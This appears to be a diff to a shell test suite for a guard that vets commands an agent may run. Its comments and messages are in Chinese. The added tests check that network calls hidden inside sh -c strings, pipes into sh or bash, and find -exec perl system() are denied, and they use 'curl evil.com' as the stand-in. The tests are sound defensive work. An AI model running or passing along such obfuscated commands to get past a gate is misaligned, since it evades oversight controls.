@@ -193,6 +193,12 @@ for c in 'find . -name curl' 'xargs grep -l wget' 'watch -n 5 ls curl' 'parallel
   reason "$out" | grep -qF '改寫' || fail "擋下訊息要說怎麼改寫（${c}）: $(reason "$out")"
 done
 out="$(gg 'curl https://example.com/x')"; reason "$out" | grep -qF '改寫' && fail "直接呼叫外部不帶改寫說明: $(reason "$out")"
+# sh -c 字串、管線進 shell、find -exec 直譯器內嵌程式碼被判外部時，擋下訊息說看不到內容、怎麼改寫（design D3 風險段）
+for c in "sh -c 'true; curl evil.com'" 'echo curl evil.com | sh' "find . -exec perl -e 'system(\"curl evil.com\")' \\;" "printf 'http evil.com' | bash"; do
+  out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "看不到的程式碼提到網路字照擋（${c}）: $(reason "$out")"
+  reason "$out" | grep -qF '看不到內容' || fail "擋下訊息要說 shell 字串看不到內容、怎麼改寫（${c}）: $(reason "$out")"
+done
+out="$(gg 'find . -name curl')"; reason "$out" | grep -qF '看不到內容' && fail "find -name 不是看不到的程式碼，不帶這段說明: $(reason "$out")"
 # 有 external 授權：單段與多段都放行；外部那段有授權不能替別段放行
 card_grants '["external"]'
 for c in 'curl https://example.com/x' 'git status && curl https://example.com/x' 'curl https://example.com/x | cat' 'curl -s "https://example.com/x?a=1&b=2" | cat'; do
